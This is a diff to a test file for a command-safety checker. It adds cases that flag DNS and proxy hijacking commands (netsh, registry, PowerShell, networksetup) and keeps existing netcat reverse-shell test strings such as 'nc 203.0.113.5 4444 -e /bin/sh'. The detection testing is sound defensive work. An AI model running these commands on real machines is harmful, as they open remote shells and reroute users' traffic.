@@ -167,3 +167,23 @@ test('colors in a script are not mistaken for nc', async () => {
   await answers(["NC='\\033[0m'; echo -e \"hi\"", "RED='\\033[0;31m'\nNC='\\033[0m'\necho -e \"${RED}no${NC}\"", 'nc -zv example.com 80; echo -e done'], ['none']);
   await answers(['nc 203.0.113.5 4444 -e /bin/sh', 'nc.exe -nv 203.0.113.5 44 -e cmd.exe', 'nc -e /bin/sh 203.0.113.5 4', 'ncat 203.0.113.5 4 -e cmd', '/bin/nc 203.0.113.5 44 -c bash', 'nc 203.0.113.5 44 \\\n  -e /bin/sh'], ['stop']);
 });
+
+test('sending the internet through another computer is seen, and resetting it is not', async () => {
+  const id = 'reroutes-your-internet', key = '"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings"';
+  for (const c of [
+    'netsh interface ip set dns "Wi-Fi" static 203.0.113.5', 'netsh interface ipv4 set dnsservers name="Ethernet" source=static address=203.0.113.5', 'netsh interface ip add dns "Wi-Fi" 203.0.113.6 index=2',
+    'netsh.exe winhttp set proxy 203.0.113.5:8080', 'powershell -c "Set-DnsClientServerAddress -InterfaceIndex 12 -ServerAddresses 203.0.113.5"', 'Get-NetAdapter | Set-DnsClientServerAddress -ServerAddresses ("203.0.113.5","203.0.113.6")',
+    `reg add ${key} /v ProxyServer /t REG_SZ /d 203.0.113.5:8080 /f`, `reg add ${key} /v AutoConfigURL /t REG_SZ /d https://example.com/a.pac /f`, `Set-ItemProperty -Path ${key.replace('HKCU', 'HKCU:')} -Name ProxyServer -Value 203.0.113.5:8080`,
+    'networksetup -setwebproxy Wi-Fi 203.0.113.5 8080', 'sudo networksetup -setsecurewebproxy "Wi-Fi" 203.0.113.5 8080', 'networksetup -setdnsservers Wi-Fi 203.0.113.5',
+  ]) {
+    const r = await read(c);
+    assert.ok(ids(r).includes(id), c);
+    assert.equal(r.answer, 'careful', c);
+    assert.deepEqual(r.unknown, [], c);
+  }
+  for (const c of [
+    'ipconfig /flushdns', 'netsh winsock reset', 'netsh int ip reset', 'netsh winhttp reset proxy', 'netsh winhttp show proxy', 'netsh interface ip show dns', 'netsh interface ip set dns "Wi-Fi" dhcp', 'netsh interface ipv4 set dnsservers name="Wi-Fi" source=dhcp',
+    'Set-DnsClientServerAddress -InterfaceIndex 12 -ResetServerAddresses', 'Get-DnsClientServerAddress', `reg query ${key} /v ProxyServer`, `reg delete ${key} /v ProxyServer /f`, 'networksetup -getdnsservers Wi-Fi', 'networksetup -setwebproxystate Wi-Fi off',
+    'netsh interface ip show dns; echo static',
+  ]) assert.ok(!ids(await read(c)).includes(id), c);
+});
